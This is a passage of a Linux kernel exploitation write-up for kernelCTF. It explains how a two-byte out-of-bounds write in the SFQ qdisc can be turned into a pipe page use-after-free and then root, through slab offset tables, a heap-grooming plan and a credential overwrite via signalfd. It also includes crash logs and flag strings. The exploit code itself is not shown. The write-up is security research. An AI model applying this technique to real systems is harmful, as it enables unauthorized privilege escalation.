+Let’s consider another example, this time utilizing `kmalloc-256` as the target cache. This cache requires one order 0 page (4KB) and can contain 16 objects, each 256 bytes in size. If he attacking SFQ Qdisc object is allocated at offset +0x00 in its page, the `0x0000` will corrupt the second object in `kmalloc-256`, specifically the field at offset 236 within it. If the attacking object is allocated at offset +0x800 instead, the ninth object will be corrupted, even in this case, at offset 236.
+
+![](https://syst3mfailure.io/two-bytes-of-madness/assets/images/1EC-256.png)
+
+What about misaligned caches, for example `kmalloc-192`? If the attacking SFQ Qdisc object is allocated at offset +0x00 in the 4KB page, the `0x0000` will corrupt the third object in the target slab, specifically, the field at offset 108 within it. If the offset of the attacking object is +0x800, the fourteenth object will be corrupted, this time the field at offset 44:
+
+![](https://syst3mfailure.io/two-bytes-of-madness/assets/images/1EC-192.png)
+
+Here, I will provide you with a table containing all the data `cache, (object in the slab, offset in the object)` for every general-purpose cache and for two other caches, `cred_jar` and `filp`. If you manage to find another object that can be corrupted to achieve privilege escalation based on this data, please ping me, I would be very curious to hear about your strategy!
+
+Expand the table
+
+| Cache | N 4KB pages | (Object, Offset) |
+|----|----|----|
+| kmalloc-8 | 1 | (62, 4), (318, 4) |
+| kmalloc-16 | 1 | (31, 12), (159, 12) |
+| kmalloc-32 | 1 | (16, 12), (80, 12) |
+| kmalloc-64 | 1 | (8, 44), (40, 44) |
+| kmalloc-96 | 1 | (6, 12), (27, 44) |
+| kmalloc-128 | 1 | (4, 108), (20, 108) |
+| kmalloc-192 | 1 | (3, 108), (14, 44) |
+| kmalloc-256 | 1 | (2, 236), (10, 236) |
+| kmalloc-512 | 2 | (1, 492), (5, 492), (9, 492), (13, 492) |
+| kmalloc-1k | 4 | (1, 492), (3, 492), (5, 492), (7, 492), (9, 492), (11, 492), (13, 492), (15, 492) |
+| kmalloc-2k | 8 | (1, 492), (2, 492), (3, 492), (4, 492), (5, 492), (6, 492), (7, 492), (8, 492), (9, 492), (10, 492), (11, 492), (12, 492), (13, 492), (14, 492), (15, 492), (16, 492) |
+| kmalloc-4k | 8 | (1, 492), (1, 2540), (2, 492), (2, 2540), (3, 492), (3, 2540), (4, 492), (4, 2540), (5, 492), (5, 2540), (6, 492), (6, 2540), (7, 492), (7, 2540), (8, 492), (8, 2540) |
+| kmalloc-8k | 8 | (1, 492), (1, 2540), (1, 4588), (1, 6636), (2, 492), (2, 2540), (2, 4588), (2, 6636), (3, 492), (3, 2540), (3, 4588), (3, 6636), (4, 492), (4, 2540), (4, 4588), (4, 6636) |
+| cred_jar | 1 | (3, 108), (14, 44) |
+| filp | 1 | (2, 236), (10, 236) |
+
+With this data in hand, I utilized `libksp`, a Python library I developed some time ago, to convert kernel structures into Python objects, allowing for various types of queries. For each cache, I searched for structures (and nested structures) with fields of 1, 2, and 4 bytes in size that could align with the offsets provided in the table above.
+
+The tool returned a very large number of results (~1400 aligned fields, including false positives), but I could not find anything useful. I was mainly looking for reference counters to set to zero so I could cause a UAF.
+
+I was about to give, up but then I noticed something interesting…
+
+![](https://syst3mfailure.io/two-bytes-of-madness/assets/images/pipe.png)
+
+I have already used pipes in multiple exploits, but I did not know how the `files` field was used, so I decided to dig into it. [pipe_inode_info](https://elixir.bootlin.com/linux/v6.6.84/source/include/linux/pipe_fs_i.h#L58) is defined as follows:
+
+``` c
+struct pipe_inode_info {
+	struct mutex               mutex;                /*     0    32 */
+	wait_queue_head_t          rd_wait;              /*    32    24 */ [1]
+	wait_queue_head_t          wr_wait;              /*    56    24 */
+	unsigned int               head;                 /*    80     4 */
+	unsigned int               tail;                 /*    84     4 */
+	unsigned int               max_usage;            /*    88     4 */
+	unsigned int               ring_size;            /*    92     4 */
+	unsigned int               nr_accounted;         /*    96     4 */
+	unsigned int               readers;              /*   100     4 */
+	unsigned int               writers;              /*   104     4 */
+	unsigned int               files;                /*   108     4 */ [2]
+	unsigned int               r_counter;            /*   112     4 */
+	unsigned int               w_counter;            /*   116     4 */
+	bool                       poll_usage;           /*   120     1 */
+	struct page *              tmp_page;             /*   128     8 */
+	struct fasync_struct *     fasync_readers;       /*   136     8 */
+	struct fasync_struct *     fasync_writers;       /*   144     8 */
+	struct pipe_buffer *       bufs;                 /*   152     8 */
+	struct user_struct *       user;                 /*   160     8 */
+
+	/* size: 168, cachelines: 3, members: 19 */
+	/* sum members: 161, holes: 1, sum holes: 7 */
+	/* last cacheline: 40 bytes */
+};
+```
+
+With our out-of-bounds write primitive, we can overwrite `pipe->files` of the third pipe in the slab `[2]` if the attacking SFQ Qdisc object is allocated at offset +0x00 in the page, or the `pipe->rd_wait` `[1]` waitqueue of the fourteenth object in the slab if the attacking `kmalloc-2k` object offset is +0x800.
+
+The `pipe->files` field, is used as a reference counter to determine when a `pipe_inode_info` structure and all the related objects need to be released. The problem is that this field cannot be controlled by using [pipe()](https://www.man7.org/linux/man-pages/man2/pipe.2.html), as this value is [always set to two](https://elixir.bootlin.com/linux/v6.6.84/source/fs/pipe.c#L892) for normal pipes. Instead, we need to use named pipes created with [mkfifo()](https://www.man7.org/linux/man-pages/man3/mkfifo.3.html).
+
+> Update: As reported by [Pumpkin](https://u1f383.github.io/), it is also possible to create a pipe using the `pipe()` syscall and then open `/proc/self/fd/<n>` to trigger `fifo_open()` and increment `pipe->files`. Very nice trick, thank you Pumpkin! I will also mention here that always in [proc/fd.c](https://elixir.bootlin.com/linux/v6.6.84/source/fs/proc/fd.c#L48) there is a `get_file()` call that can be very useful in some special cases… :)
+
+When a named pipe is opened, [fifo_open()](https://elixir.bootlin.com/linux/v6.6.84/source/fs/pipe.c#L1102) is called. If `inode->i_pipe` is not present, a new `pipe_inode_info` object is allocated by [alloc_pipe_info()](https://elixir.bootlin.com/linux/v6.6.84/source/fs/pipe.c#L788) in `kmalloc-cg-192` and `pipe->files` incremented. If `inode->i_pipe` is already present, then only `pipe->files` is incremented:
+
+``` c
+static int fifo_open(struct inode *inode, struct file *filp)
+{
+	struct pipe_inode_info *pipe;
+	bool is_pipe = inode->i_sb->s_magic == PIPEFS_MAGIC;
+	int ret;
+
+	filp->f_version = 0;
+
+	spin_lock(&inode->i_lock);
+	if (inode->i_pipe) {
+		// inode->i_pipe already present, increment the pipe->files counter
+		pipe = inode->i_pipe;
+		pipe->files++; // [1]
+		spin_unlock(&inode->i_lock);
+	} else {
+		// inode->i_pipe is not present, allocate a new pipe_inode_info object
+		spin_unlock(&inode->i_lock);
+		pipe = alloc_pipe_info(); // [2]
+		if (!pipe)
+			return -ENOMEM;
+		pipe->files = 1;
+		// ...
+		inode->i_pipe = pipe;
+		// ...
+	}
+	filp->private_data = pipe;
+
+    // ...
+}
+
+struct pipe_inode_info *alloc_pipe_info(void)
+{
+	// ...
+	// sizeof(struct pipe_inode_info) = 168. GFP_KERNEL_ACCOUNT is set
+	// So it goes into kmalloc-cg-192
+	pipe = kzalloc(sizeof(struct pipe_inode_info), GFP_KERNEL_ACCOUNT);
+	// ...
+}
+```
+
+When the file descriptor of a named pipe is closed, [put_pipe_info()](https://elixir.bootlin.com/linux/v6.6.84/source/fs/pipe.c#L705) is called, and if `--pipe->files` is 0, the `pipe_inode_info` structure and all the associated objects are released:
+
+``` c
+static void put_pipe_info(struct inode *inode, struct pipe_inode_info *pipe)
+{
+	int kill = 0;
+
+	spin_lock(&inode->i_lock);
+	if (!--pipe->files) {
+		inode->i_pipe = NULL;
+		kill = 1;
+	}
+	spin_unlock(&inode->i_lock);
+
+	if (kill)
+		free_pipe_info(pipe);
+}
+```
+
+Pipe deallocation is performed by [free_pipe_info()](https://elixir.bootlin.com/linux/v6.6.84/source/fs/pipe.c#L836). This function starts iterating through all the pipe buffers, and releases them by calling `pipe_buf_release()`, which internally calls `buff->ops->release()` ([anon_pipe_buf_release()](https://elixir.bootlin.com/linux/v6.6.84/source/fs/pipe.c#L125)).
+
+The very interesting part is that upon release, `free_pipe_info()` also frees the `pipe->tmp_page` if present. In our case, this would cause a page-UAF, as we still have access to the freed pipe. This is a very powerful primitive!
+
+``` c
+static void anon_pipe_buf_release(struct pipe_inode_info *pipe,
+				  struct pipe_buffer *buf)
+{
+	struct page *page = buf->page;
+
+	if (page_count(page) == 1 && !pipe->tmp_page)
+		pipe->tmp_page = page;
+	else
+		put_page(page); // ***
+}
+
+void free_pipe_info(struct pipe_inode_info *pipe)
+{
+	unsigned int i;
+
+	// ...
+
+	for (i = 0; i < pipe->ring_size; i++) {
+		struct pipe_buffer *buf = pipe->bufs + i;
+		if (buf->ops)
+			pipe_buf_release(pipe, buf);
+	}
+
+	// ...
+
+	if (pipe->tmp_page)
+		__free_page(pipe->tmp_page); // ***
+	kfree(pipe->bufs);
+	kfree(pipe);
+}
+```
+
+It looks like we have finally found a valid victim object; now we need to find a way to reliably control the kernel memory layout.
+
+## Controlling The Kernel Memory Layout
+
+We have identified our target object. We know it is allocated in `kmalloc-cg-192` by `alloc_pipe_info()`, and we know that with our out-of-bounds write, assuming we can achieve good control over kernel memory, we have a 50% chance of overwriting `pipe->files` instead of `pipe->rd_wait`, and trigger a page-UAF that can provide us with a R/W primitive in an arbitrary page of memory.
+
+Now, we need to control the kernel memory layout, as this moment, we are in this situation:
+
+![](https://syst3mfailure.io/two-bytes-of-madness/assets/images/somewhere.png)
+
+What I did was start thinking about memory in logical blocks of 256KB each, with the goal of alternating between a 256KB memory block containing attacking objects (grey blocks) with one or more, containing victim objects (red blocks):
+
+![](https://syst3mfailure.io/two-bytes-of-madness/assets/images/segmented.png)
+
+The attacking object, a SFQ Qdisc (`struct Qdisc` + `struct sfq_sched_data`) is allocated in `kmalloc-2k`. According to `/proc/slabinfo`, a `kmalloc-2k` slab requires one order 3 page and can hold 16 objects, each 2KB in size.
+
+Therefore, assuming we can access a contiguous portion of memory, if we logically partition the kernel memory into multiple blocks of 256KB each, we can populate a 256KB block with 8 order 3 pages (corresponding to 8 `kmalloc-2k` slabs) by allocating 128 `kmalloc-2k` objects in a row. This would result in the following situation in memory:
+
+![](https://syst3mfailure.io/two-bytes-of-madness/assets/images/partitioned.png)
+
+Then we proceed to fill the next 256KB block with 64 order 0 pages (corresponding to 64 `kmalloc-192` slabs). Each `kmalloc-192` slab holds 21 object, each 192 bytes in size. This means that if we want to fill 256KB of memory, we need to allocate 1344 `kmalloc-192` objects:
+
+![](https://syst3mfailure.io/two-bytes-of-madness/assets/images/partitioned-2.png)
+
+> Please note that the memory layout described above can only be theoretically achieved. In reality, many variables cannot be controlled. For instance, when `alloc_pipe_info()` is called, `pipe_inode_info` is not the only structure being allocated, there are also `pipe_buffers` and other structures. The same is true for the SFQ Qdisc: after the qdisc, other objects are allocated as well. While we can try to mitigate the noise, achieving that perfect layout would be very difficult, if not impossible.
+>
+> Moreover, we don’t know when a new slab is allocated (perhaps [SLUBStick](https://github.com/isec-tugraz/SLUBStick) could help in this case). We also don’t know if other pages are being freed by other processes, which could disrupt our attempt to access a contiguous portion of memory, and so on. However, attempting to obtain this memory layout is a good starting point.
+
+Now, the kernel page allocator organizes pages of a different order and migration type in different freelists. If we want alternate between a 256KB block containing 8 order 3 pages (or 8 `kmalloc-2k` slabs) and a 256KB block containing 64 order 0 pages (or 64 `kmalloc-cg-192` slabs), we first need to drain all the PCP lists for the for the unmovable migration type (kernel slabs are allocated using this migration type) and possibly all the buddy freelist for the same migration type, from order 0 up to order 3 or even higher.
+
+This way, subsequent requests will force the buddy allocator to split higher order pages into lower order buddies. This will give us access to relatively large portions of contiguous memory. If you are not familiar with the Linux Buddy allocator, or just need a quick refresh, I recently condensed some of my notes in an article: [A Quick Dive Into The Linux Page Allocator](https://syst3mfailure.io/linux-page-allocator).
+
+Our goal is to reach the following memory configuration (or at least something similar), with a block of 256KB containing 128 `kmalloc-2k` objects (8 order 3 pages) and the subsequent 256KB block containing 1344 `kmalloc-cg-192` objects (64 order 0 pages):
+
+![](https://syst3mfailure.io/two-bytes-of-madness/assets/images/writes.png)
+
+> This memory layout can also be used to trigger the bug multiple times from different 256KB blocks, but in our exploit, we will use a single write.
+
+## Exploitation Strategy
+
+To sum it up, with the following strategy, we should be able to go from `0x0000` written 256KB+ out of bounds to page-UAF and achieve arbitrary R/W in a page of memory:
+
+- Create many named pipes using `mkfifo()`.
+- Drain unmovable pages from order 0 to 3.
+- Alternate between a 256KB block of memory containing SFQ Qdiscs and another block containing named pipes. At this stage, for all the pipes, `pipe->files == 1`.
+- Use the OOB write to set `pipe->files` of one of the pipes to 0. For all the pipes, `pipe->files == 1`, for the victim pipe, `pipe->files == 0`.
+- Reopen all the nemed pipes to increment `pipe->files`. For all the pipes, `pipe->files == 2`, for the victim pipe, `pipe->files == 1`.
+- Close all the named pipes, so `pipe->files` is decremented. For all the pipes, `pipe->files == 1`, for the victim pipe, `pipe->files == 0`.
+- `free_pipe_inode()` is called, the victim pipe is released, and `pipe->tmp_page` is freed, causing a page-UAF as we still have control over this page through the named pipe file descriptor obtained during the pipe spray in the third step.
+
+The page we just freed, was [origially allocated in pipe_write()](https://elixir.bootlin.com/linux/v6.6.84/source/fs/pipe.c#L502). Notice the GFP flags: `page = alloc_page(GFP_HIGHUSER | __GFP_ACCOUNT);`. As we can read from the [kernel documentation](https://www.kernel.org/doc/html/latest/core-api/memory-allocation.html):
+
+``` txt
+GFP_HIGHUSER means that the allocated memory is not movable, 
+but it is not required to be directly accessible by the kernel. 
+An example may be a hardware allocation that maps data directly 
+into userspace but has no addressing limitations.
+```
+
+This indicates that the kernel is requesting an unmovable order 0 page. So when the page is freed, we can easily reclaim it with a slab allocated in a order 0 page with the same migration type.
+
+We can use a `filp` slab, more precisely a `filp` slab containing `signalfd` files. Then, we can use `pipe_read()` and `pipe_write()` to swap the `file->private_data` pointer with `file->f_cred`, and use multiple writes to overwrite the process credentials with zeros, thanks to the most significant bytes of the `signalfd_ctx` mask via `do_signalfd4()`:
+
+``` c
+static int do_signalfd4(int ufd, sigset_t *mask, int flags)
+{
+	struct signalfd_ctx *ctx;
+
+	// ...
+
+	if (flags & ~(SFD_CLOEXEC | SFD_NONBLOCK))
+		return -EINVAL;
+
+	sigdelsetmask(mask, sigmask(SIGKILL) | sigmask(SIGSTOP));
+	signotset(mask);
+
+	if (ufd == -1) {
+		struct file *file;
+
+		ctx = kmalloc(sizeof(*ctx), GFP_KERNEL);
+		if (!ctx)
+			return -ENOMEM;
+
+		ctx->sigmask = *mask;
+
+		// ...
+		file = anon_inode_getfile("[signalfd]", &signalfd_fops, ctx,
+				       O_RDWR | (flags & O_NONBLOCK));
+		// ...
+	} else {
+		// ...
+		// We swapped file->private_data with file->f_cred
+		// So here ctx = file->f_cred
+		ctx = fd_file(f)->private_data; 
+		// ...
+		ctx->sigmask = *mask; // Overwrite f_cred
+		// ...
+	}
+
+	return ufd;
+}
+```
+
+## Exploit Analysis
+
+------------------------------------------------------------------------
+
+This section will be updated as soon as the exploit is published in the [Google Security Research](https://github.com/google/security-research) repository. If you are interested, keep an eye on PRs.
+
+------------------------------------------------------------------------
+
+![](https://syst3mfailure.io/two-bytes-of-madness/assets/images/exploit.gif)
+
+## Additional Notes
+
+In my local environment, I was able to get root privileges about 30% of the times without crashing the kernel. Here are some insights to improve stability.
+
+The most common crash caused by the exploit occurs when the `pipe->rd_wait` waitlist is corrupted by the `0x0000` instead of `pipe->files`.
+
+If this list is corrupted, a general protection fault is triggered by `wake_up_interruptible_sync_poll()` when [pipe_write() is used to write data to the empty pipe](https://elixir.bootlin.com/linux/v6.6.84/source/fs/pipe.c#L575) or [pipe_read() is used to read data from the pipe without emptying it](https://elixir.bootlin.com/linux/v6.6.84/source/fs/pipe.c#L393).
+
+Notice how the infamous `0x0000` corrupted one of the `pipe->rd_wait` pointers:
+
+``` txt
+[   44.490678] general protection fault, probably for non-canonical address 0xffff00008f2fa9e8: 0000 [#1] PREEMPT SMP PTI
+[   44.492224] CPU: 0 PID: 392 Comm: exp Not tainted 6.6.84 #1
+[   44.493043] Hardware name: QEMU Standard PC (i440FX + PIIX, 1996), BIOS 1.16.2-debian-1.16.2-1 04/01/2014
+[   44.494427] RIP: 0010:__wake_up_common+0x4c/0x180
+[   44.495162] Code: 24 0c 89 4c 24 08 4d 85 c9 74 0a 41 f6 01 04 0f 85 a3 00 00 00 48 8b 43 08 4c 8d 40 ...
+...
+[   44.507085] Call Trace:
+[   44.507434]  <TASK>
+[   44.507735]  ? die_addr+0x32/0x80
+[   44.508189]  ? exc_general_protection+0x14c/0x3c0
+[   44.508808]  ? try_charge_memcg+0x3ae/0x8b0
+[   44.509385]  ? asm_exc_general_protection+0x22/0x30
+[   44.510054]  ? __wake_up_common+0x4c/0x180
+[   44.510533]  ? _copy_from_iter+0x57/0x500
+[   44.511025]  __wake_up_common_lock+0x82/0xd0
+[   44.511631]  pipe_write+0x372/0x720
+[   44.512135]  ? apparmor_file_permission+0x82/0x180
+[   44.512807]  vfs_write+0x393/0x440
+[   44.513264]  ksys_write+0xb7/0xf0
+[   44.513680]  do_syscall_64+0x5e/0x90
+```
+
+Since achieving 90% stability with a bug like this can be very challenging (if not impossible), and I was uncertain about winning the race for the LTS slot (spoiler: I was right), I did not focus on the stability aspect. However, I believe that it is possible to identify the corrupted pipe without relying on `pipe_read()` and `pipe_write()`, but rather through a side-channel using [pipe_ioctl()](https://elixir.bootlin.com/linux/v6.6.84/source/fs/pipe.c#L613).
+
+``` c
+static long pipe_ioctl(struct file *filp, unsigned int cmd, unsigned long arg)
+{
+	struct pipe_inode_info *pipe = filp->private_data;
+	unsigned int count, head, tail, mask;
+
+	switch (cmd) {
+	case FIONREAD:
+		__pipe_lock(pipe);
+		count = 0;
+		head = pipe->head;
+		tail = pipe->tail;
+		mask = pipe->ring_size - 1;
+
+		while (tail != head) {
+			count += pipe->bufs[tail & mask].len; // ***
+			tail++;
+		}
+		__pipe_unlock(pipe);
+
+		return put_user(count, (int __user *)arg);
+
+// ...
+```
+
+When the pipe is freed and the UAF condition occurs, `free_pipe_info()` will also free `pipe->bufs`. This will cause the slab obfuscated freelist pointer to overlap with `len` and `offset` of one of the pipe buffers. Since we still have access to this pipe, `pipe_ioctl()` can be utilized to retrieve the number of bytes present in the pipe. If this size is very large, it indicates that we have found the corrupted pipe:
+
+![](https://syst3mfailure.io/two-bytes-of-madness/assets/images/pipe-ioctl.png)
+
+Another theoretically possible side channel (this is more complex, but fun!) would involve opening the pipes as write-only, so `pipe->readers = 0` for all the pipes. When `free_inode_info()` frees the pipe, the slab obfuscated freelist pointer overlaps with `pipe->nr_accounted` and `pipe->readers` of `pipe_inode_info`, resulting in a very large `pipe->readers` value:
+
+![](https://syst3mfailure.io/two-bytes-of-madness/assets/images/pipe-readers.png)
+
+By default, an attempt to write to a write-only pipe without any active readers, results in a `SIGPIPE` (which can be handled in user-space using `sigaction()`) at the [very beginning of pipe_write()](https://elixir.bootlin.com/linux/v6.6.84/source/fs/pipe.c#L446). This means that if we write to all the pipes, we can identify the corrupted one when `SIGPIPE` is not received:
+
+``` c
+static ssize_t
+pipe_write(struct kiocb *iocb, struct iov_iter *from)
+{
+	// ...
+
+	if (!pipe->readers) {
+		send_sig(SIGPIPE, current, 0);
+		ret = -EPIPE;
+		goto out;
+	}
+
+	// ...
+}
+```
+
+#### Mitigation Instance
+
+Although I managed to steal the mitigation instance flag using the same binary, the mitigations had a ***significant*** impact on stability. The main problem is caused by [slab_virtual guard pages](https://github.com/thejh/linux/blob/b219722eaea721e7ddc86aa68bdb864d78c4347b/mm/slub.c#L1740), unmapped space between slabs created when a new slab is allocated (see [alloc_slab_meta()](https://github.com/thejh/linux/blob/b219722eaea721e7ddc86aa68bdb864d78c4347b/mm/slub.c#L2107)):
+
+``` c
+	/*
+	 * [data_range_start, data_range_end) is the virtual address range where
+	 * this slab's objects will be mapped.
+	 * We want alignment appropriate for the order. Note that this could be
+	 * relaxed based on the alignment requirements of the objects being
+	 * allocated, but for now, we behave like the page allocator would.
+	 */
+	data_range_start = ALIGN(old_base + slub_virtual_guard_size, alloc_size);
+	data_range_end = data_range_start + alloc_size;
+```
+
+Sometimes the `0x0000` written out of bounds hits one of these guard pages, leading to an inevitable crash. I could not find a way to bypass this issue, so I chose not to occupy the mitigation instance slot with a non-eligible submission. Here is the crash caused by a guard page:
+
+``` txt
+[   16.989954] BUG: unable to handle page fault for address: fffffe89224961ec
+[   16.992109] #PF: supervisor read access in kernel mode
+[   16.993716] #PF: error_code(0x0000) - not-present page
+[   16.995909] PGD 100041067 P4D 100041067 PUD 4e1db067 PMD 684a1067 PTE 0
+[   16.998056] Oops: 0000 [#1] PREEMPT SMP NOPTI
+[   16.999440] CPU: 0 PID: 0 Comm: swapper/0 Not tainted 6.6.0+ #1
+[   17.001285] Hardware name: QEMU Standard PC (i440FX + PIIX, 1996), BIOS 1.14.0-2 04/01/2014
+[   17.003840] RIP: 0010:sfq_dequeue+0x112/0x290
+[   17.005252] Code: 0f b7 5a 10 41 8d 5b ff 66 41 89 5a 10 66 45 39 c1 0f 84 10 01 00 00 48 03 81 ...
+```
+
+The slot is still free, so if you can find a solution to this problem and achieve 70% stability, go for it! And if you do, please let me know! :)
+
+## Conclusion
+
+This has been quite a journey! If you’ve made it this far, I hope you found this article helpful and learned something new. This was probably the most fun exploit I’ve worked on, and I learned a lot, particularly about the importance of perseverance in this field.
+
+A huge thanks goes to [FizzBuzz101](https://willsroot.io) for all the support, and to [0xTen](https://twitter.com/_0xTen) for providing me with his kernelCTF automatic flag submitter, a program he originally used to win the race for the slot when he [exploited a 0-day](https://github.com/google/security-research/blob/master/pocs/linux/kernelctf/CVE-2024-41010_lts/docs/exploit.md) on Google’s systems.
+
+In the end, despite the exploit working on all instances, I only managed to secure the COS 105 slot. The race for the LTS slot is very hard, and when I targeted 6.6.86, my pwntools script used to deliver the exploit broke badly resulting in a delayed submission (LOL).
+
+The title of this article is inspired by [Four Bytes Of Power](https://a13xp0p0v.github.io/2021/02/09/CVE-2021-26708.html) by Alex Popov, an article where he explains his journey in exploiting a race condition bug in the vsock subsystem. His article is one of those that sparked my interest in kernel exploitation, so if you haven’t read it yet, you definitely should! In the end, four bytes gave him power, while `0x0000` drove me mad.
+
+------------------------------------------------------------------------
+
+```
+// COS 105 & 109
+kernelCTF{v1:cos-105-17412.535.78:1744836032:f828e5a14888c35b28da48b6c5fc4669f85e446b}
+kernelCTF{future:v1:cos-109-17800.436.91:1744964166:18ce6300c303f19fe10bc52cc13643051cd92aeb}
+
+// LTS 6.6.84 & .86
+kernelCTF{v1:lts-6.6.84:1744836483:e99dfaf20fb7a3716b032908163b0df856bb7466}
+kernelCTF{v1:lts-6.6.86:1744977684:ef6fa48de28a76c73547188b105c5757b35aebf7}
+
+// Mitigation instnace
+kernelCTF{v1:mitigation-v4-6.6:1744837734:42ca482efc2dd4463b1e899b440be32785385ce4}
+```
+
+------------------------------------------------------------------------
+
+## References
+
+- Exploiting the Linux kernel via packet sockets (<https://googleprojectzero.blogspot.com/2017/05/exploiting-linux-kernel-via-packet.html>)
+- SLUBStick (<https://github.com/isec-tugraz/SLUBStick>)
+- Four Bytes of Power: Exploiting CVE-2021-26708 in the Linux kernel (<https://a13xp0p0v.github.io/2021/02/09/CVE-2021-26708.html>)
